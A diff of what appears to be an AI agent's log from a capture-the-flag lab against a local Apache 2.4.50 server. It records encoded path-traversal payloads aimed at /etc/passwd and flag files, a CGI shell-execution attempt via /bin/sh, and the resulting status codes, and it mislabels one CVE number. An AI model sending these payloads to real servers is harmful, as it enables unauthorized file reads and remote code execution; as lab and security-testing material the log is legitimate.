@@ -1,0 +1,80 @@
+# Task 1-3-2 Timeline Diff
+# Generated at: 2026-12-03 13:19:27
+
+## Timeline Changes:
+
+--- a/content
++++ b/content
+@@ -1,16 +1,38 @@
+ <|AI_CACHE_FROZEN_semi-dynamic|>
+-<|TIMELINE_h1788152653v1|>
+-# compressed_head covered_end_item_id=519 covered_end_at_ms=1788152653704 version=1
++<|TIMELINE_h1788153291v2|>
++# compressed_head covered_end_item_id=702 covered_end_at_ms=1788153291801 version=2
+ [compressed/head]
+-目标: http://127.0.0.1:32796 (Apache/2.4.50 Unix, CVE-2021-41773/42019)
++## 阶段一：CVE-2021-42019 文件读取通道探测（任务 1-1-3，已终止）
++
++**核心结论**：在 Apache 2.4.50 (Unix) 上，GET 方式的路径穿越文件读取不可用。所有测试 Payload 均返回非 200 状态码。
+ 
+-1. 环境确认 (Step 13): scan_port 确认端口开放，指纹确认为 Apache 2.4.50。首页为 'Old-School Developers Portfolio'。
+-2. 单编码测试 (CVE-2021-41773, Step 35): Payload `/icons/.%2e/...` 返回 HTTP 400 Bad Request。结论：单编码穿越在 2.4.50 上不可用（被修复）。
+-3. 双编码测试 (CVE-2021-42019, Step 63): Payload `/icons/.%252e/...` 返回 HTTP 404 Not Found。结论：双编码被服务器解析但路径不存在（疑似 /icons/ 目录未挂载或配置不同）。
+-4. 负向对照 (Step 89): 直接请求 `/etc/passwd` 返回 404，排除默认 Alias 泄露可能。
+-5. 关键洞察 (Step 16 Thinking): 分析发现 404 而非 400 说明 Apache 处理了请求但未找到文件。从 `/usr/local/apache2/icons/` 到根目录 `/` 需要 4 层 `../`，原 Payload 仅含 3 层，导致路径截断在 `/usr/etc/passwd`。需增加遍历层级至 5 段（4个 `..`）或使用其他前缀如 `/cgi-bin/`。
+-6. 当前状态: 准备使用 do_http_request 发送修正后的深层遍历 Payload (`.%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e`) 以尝试读取 /etc/passwd。
+-<|TIMELINE_END_h1788152653v1|>
++**关键证据与失败分析**：
++1. **单编码 (`.%2e`)**：返回 HTTP 400 Bad Request。Apache 2.4.50 已修复 CVE-2021-41773，直接拒绝畸形路径。
++2. **双编码 (`.%252e`)**：
++   - 初始测试使用 3 层 `../`（Payload: `/icons/.%252e/%252e%252e/%252e%252e/etc/passwd`），返回 404。
++   - 深度分析发现：从 Alias 目录 `/usr/local/apache2/icons/` 到根目录 `/` 需 4 层 `../`。修正为 4 层 `../`（5 段 Payload）后，仍返回 404。
++   - 推论：服务器未配置 `/icons/`、`/cgi-bin/` 或 `/manual/` 的 Alias 指向可遍历目录，或 mod_alias 模块未启用文件服务功能。
++3. **特殊编码 (`%%32%65`)**：
++   - 自动化工具（`do_http_request`, `send_http_request_packet`）会将 `%` 二次编码为 `%25`，导致 Payload 变为 `%25%2532%2565`，无法触发漏洞。
++   - 原始 Socket 测试因 Python 字节字面量转义问题（`%%65` vs `%65`）发送错误字节，导致 400/500 错误，未能验证该特定绕过向量。
++   - `send_http_request_packet` 发送 mangled payload 时返回 500 Internal Server Error，暗示 Apache 内部路径解析器报错，但无法确认为有效利用。
++4. **负向对照**：直接请求 `/etc/passwd` 返回 404，排除默认 Alias 泄露。
++
++**决策影响**：因文件读取通道全部失败，前置依赖该通道的后续任务被调整。CGI RCE 被判定为独立向量，不再依赖文件读取成功作为前置条件。
++
++---
++
++## 阶段二：CGI RCE 单编码测试（任务 1-2-1，已完成）
++
++**目标**：测试 `/cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/bin/sh` 的 CGI 远程代码执行能力。
++
++**结果**：
++- 构造 GET 请求，Header 包含 `Content-Type: application/x-www-form-urlencoded`，Body 为 `echo test`。
++- 响应：**HTTP 400 Bad Request**。
++- 结论：单编码 `.%2e` 在 CGI 路径下同样被 Apache 2.4.50 的安全机制拦截，RCE 通道不可达。
++
++**当前状态**：单编码 CGI RCE 确认失败。下一步需尝试双编码 (`%%32%65`) 的 POST 请求，且必须通过原始 Socket 发送以保留 `%%` 序列。
++<|TIMELINE_END_h1788153291v2|>
+ <|TIMELINE_b3t1788152580|>
+ # bucket=2026/12/03 13:03:00-13:06:00 interval=3m
+ 13:04:14 [tool/bash ok]
+@@ -2371,4 +2393,22 @@ 推荐工具：do_http_request; web_fingerprint; run_yaml_poc
+ 13:18:50 [text/intent_context_enrichment]
+ [intent_context_enrichment] [task:1-3-2]:
+ 已补充能力上下文
++13:18:50 [text/current task user input]
++[current task user input] [task:1-3-2]:
++任务名称: 通过路径穿越直接读取候选 Flag 文件（兜底）
++任务目标: 若 CGI RCE 不可用（返回 403/500）或 RCE 枚举未发现 flag 文件，使用已验证成功的路径穿越 payload（单编码或双编码）直接读取候选 flag 文件路径。逐一发送 GET 请求：1) /icons/.%252e/%252e%252e/%252e%252e/%252e%252e/flag；2) /icons/.%252e/%252e%252e/%252e%252e/%252e%252e/flag.txt；3) /icons/.%252e/%252e%252e/%252e%252e/%252e%252e/root/flag；4) /icons/.%252e/%252e%252e/%252e%252e/%252e%252e/root/flag.txt；5) /icons/.%252e/%252e%252e/%252e%252e/%252e%252e/flag_flag。判定标准：任一请求返回 200 且响应体包含 flag 格式字符串即成功。若全部返回 404 则记录每个路径的响应状态码，标记为需扩大搜索范围或人工介入。此子任务完成条件：5 个候选路径全部测试完毕，每个有明确响应记录。
++13:19:12 [text/iteration]
++[iteration] [task:1-3-2]:
++<|TIMELINE_MODEL_THINKING_zdjgqo|>
++The current task is 1-3-2: "通过路径穿越直接读取候选 Flag 文件（兜底）". The task's precondition is: "若 CGI RCE 不可用（返回 403/500）或 RCE 枚举未发现 flag 文件". However, from the evidence, CGI RCE IS available (confirmed in 1-2-2) AND flag was found and read successfully (confirmed in 1-3-1: `flag{34bf3705-7f13-4540-b94f-273371c323f1}`). The fallback conditions are NOT met, so this task should be skipped.
++<|TIMELINE_MODEL_THINKING_END_zdjgqo|>
++
++[default]======== ReAct iteration 1 ========
++Reason/Next-Step: 兜底前置条件不满足，RCE已成功且flag已获取，直接收口
++13:19:13 [text/finish]
++[finish] [task:1-3-2]:
++AI decided mark the current Task is finished
++13:19:13 [text/iteration]
++[iteration] [task:1-3-2]:
++[default]ReAct Iteration Done[1] max:10000 continue to next iteration
+ <|TIMELINE_END_b3t1788153480|>
+\ No newline at end of file
